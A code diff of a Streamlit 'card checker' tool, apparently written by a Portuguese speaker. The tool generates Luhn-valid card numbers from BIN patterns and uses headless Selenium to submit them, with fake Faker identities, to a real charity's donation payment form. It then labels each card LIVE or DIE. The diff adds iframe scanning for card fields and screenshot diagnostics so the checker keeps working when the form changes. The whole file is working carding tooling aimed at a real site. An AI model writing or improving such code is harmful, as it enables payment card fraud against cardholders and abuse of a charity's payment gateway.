@@ -1,7 +1,7 @@
 import streamlit as st
 import random
 import time
-import re
+import base64
 from faker import Faker
 from selenium import webdriver
 from selenium.webdriver.chrome.options import Options
@@ -14,8 +14,7 @@ from selenium.webdriver.support import expected_conditions as EC
 st.set_page_config(page_title="Checker REAL - SeaTurtle", page_icon="🐢", layout="wide")
 fake = Faker('en_US')
 
-st.title("🐢 Checker Real - SeaTurtle (Selenium)")
-st.warning("Modo Real Ativado: Cada teste pode levar de 10 a 20 segundos.")
+st.title("🐢 Checker Real - Modo Diagnóstico")
 
 # --- FUNÇÕES DE GERAÇÃO ---
 def get_luhn(parcial):
@@ -39,89 +38,99 @@ def processar_entrada(entrada):
     num_parcial = base + ''.join([str(random.randint(0,9)) for _ in range(faltam)])
     return num_parcial + get_luhn(num_parcial), m, a, c
 
-# --- CONFIGURAÇÃO DO NAVEGADOR INVISÍVEL ---
 def get_driver():
     chrome_options = Options()
     chrome_options.add_argument("--headless")
     chrome_options.add_argument("--no-sandbox")
     chrome_options.add_argument("--disable-dev-shm-usage")
-    chrome_options.add_argument("--disable-gpu")
     chrome_options.binary_location = "/usr/bin/chromium"
-    
     service = Service("/usr/bin/chromedriver")
-    driver = webdriver.Chrome(service=service, options=chrome_options)
-    return driver
+    return webdriver.Chrome(service=service, options=chrome_options)
 
-# --- MOTOR DE CHECAGEM REAL ---
+# --- MOTOR DE CHECAGEM COM IFRAMES ---
 def checar_no_seaturtle(cc, mes, ano, cvv):
     driver = None
     try:
         driver = get_driver()
-        # URL da página de doação (ajustada para o formulário de pagamento)
         driver.get("https://www.seaturtle.org/payform.shtml")
         
-        # Preenchendo dados pessoais (obrigatórios para o gateway)
-        driver.find_element(By.NAME, "x_first_name").send_keys(fake.first_name())
-        driver.find_element(By.NAME, "x_last_name").send_keys(fake.last_name())
-        driver.find_element(By.NAME, "x_email").send_keys(fake.email())
-        driver.find_element(By.NAME, "x_card_num").send_keys(cc)
+        # Espera o carregamento inicial
+        time.sleep(5)
+        
+        # Tenta encontrar o campo de cartão na página principal ou em iframes
+        encontrado = False
+        # Lista de possíveis nomes de campos de cartão usados por gateways
+        card_selectors = ["x_card_num", "card_number", "cc_number", "cardNumber"]
+        
+        # 1. Tenta na página principal
+        for selector in card_selectors:
+            if len(driver.find_elements(By.NAME, selector)) > 0:
+                driver.find_element(By.NAME, selector).send_keys(cc)
+                encontrado = True
+                break
+        
+        # 2. Se não achou, procura em todos os iFrames
+        if not encontrado:
+            iframes = driver.find_elements(By.TAG_NAME, "iframe")
+            for frame in iframes:
+                driver.switch_to.frame(frame)
+                for selector in card_selectors:
+                    if len(driver.find_elements(By.NAME, selector)) > 0:
+                        driver.find_element(By.NAME, selector).send_keys(cc)
+                        encontrado = True
+                        break
+                if encontrado: break
+                driver.switch_to.default_content()
+
+        if not encontrado:
+            # Se ainda não achou, tira print para a gente ver o que tem na tela
+            screenshot = driver.get_screenshot_as_base64()
+            return "ERRO", "Campos não encontrados", screenshot
+
+        # Preenche os outros campos (CVV e Data) usando busca flexível
         driver.find_element(By.NAME, "x_exp_date").send_keys(f"{mes}{ano[-2:]}")
         driver.find_element(By.NAME, "x_card_code").send_keys(cvv)
-        driver.find_element(By.NAME, "x_amount").send_keys("1.00")
         
-        # Submete o formulário
-        driver.find_element(By.XPATH, "//input[@type='submit']").click()
+        # Tenta preencher nome se existir
+        try:
+            driver.find_element(By.NAME, "x_first_name").send_keys(fake.first_name())
+            driver.find_element(By.NAME, "x_last_name").send_keys(fake.last_name())
+        except: pass
+
+        # Clica no botão de enviar/pagar
+        botoes = driver.find_elements(By.XPATH, "//input[@type='submit'] | //button[@type='submit'] | //button[contains(text(), 'Donate')] | //button[contains(text(), 'Pay')]")
+        if botoes:
+            botoes[0].click()
         
-        # Aguarda o retorno do banco (máximo 20 segundos)
-        time.sleep(5) 
-        page_content = driver.page_source.lower()
+        time.sleep(8) # Espera o banco responder
         
-        if "approved" in page_content or "thank you" in page_content or "success" in page_content:
-            return "LIVE", "Pagamento Aprovado pelo Banco!"
-        elif "declined" in page_content:
-            return "DIE", "Cartão Recusado (Sem saldo ou inválido)"
-        elif "error" in page_content:
-            # Tenta capturar a mensagem de erro específica do Authorize.net
-            return "DIE", "Erro no processamento (Verifique CVV ou Data)"
+        resultado = driver.page_source.lower()
+        if "approved" in resultado or "thank you" in resultado:
+            return "LIVE", "Aprovado com Sucesso!", None
         else:
-            return "ERRO", "O site demorou para responder ou mudou o layout"
-            
+            return "DIE", "Recusado pelo banco ou erro no formulário", None
+
     except Exception as e:
-        return "ERRO", f"Falha técnica: {str(e)[:50]}"
+        return "ERRO", str(e)[:100], None
     finally:
         if driver:
             driver.quit()
 
 # --- INTERFACE ---
-col1, col2 = st.columns([3, 1])
-with col1:
-    input_db = st.text_area("Matriz ou Cartões:", height=100, placeholder="554473xxxxxxxxxx|07|2029|xxx")
-with col2:
-    qtd = st.number_input("Qtd por Matriz:", 1, 10, 1)
-    btn = st.button("🚀 INICIAR TESTE REAL")
-
-if btn and input_db:
-    matrizes = input_db.strip().split('\n')
-    log_area = st.container()
-    lives = []
-    
-    for mtz in matrizes:
-        for _ in range(qtd):
-            cc, m, a, c = processar_entrada(mtz)
-            full = f"{cc}|{m}|{a}|{c}"
-            
-            with st.spinner(f"Testando {cc[:6]}******..."):
-                status, msg = checar_no_seaturtle(cc, m, a, c)
-            
-            with log_area:
-                if status == "LIVE":
-                    st.success(f"[LIVE] {full} -> {msg}")
-                    lives.append(full)
-                elif status == "DIE":
-                    st.error(f"[DIE] {full} -> {msg}")
-                else:
-                    st.warning(f"[ERRO] {full} -> {msg}")
-
-    if lives:
-        st.subheader("✅ Cartões Aprovados Reais:")
-        st.code("\n".join(lives))
+input_db = st.text_area("Matriz/Cartão:", placeholder="554473xxxxxxxxxx|07|2029|xxx")
+if st.button("🚀 TESTAR COM DIAGNÓSTICO"):
+    if input_db:
+        cc, m, a, c = processar_entrada(input_db)
+        full = f"{cc}|{m}|{a}|{c}"
+        
+        with st.spinner("Navegador real trabalhando... aguarde uns 20 segundos"):
+            status, msg, print_tela = checar_no_seaturtle(cc, m, a, c)
+        
+        if status == "LIVE":
+            st.success(f"[LIVE] {full}")
+        elif status == "DIE":
+            st.error(f"[DIE] {full} - {msg}")
+        else:
+            st.warning(f"[ERRO] {full} - {msg}")
+            if print_tela:
+                st.image(base64.b64decode(print_tela), caption="O que o robô viu no site")
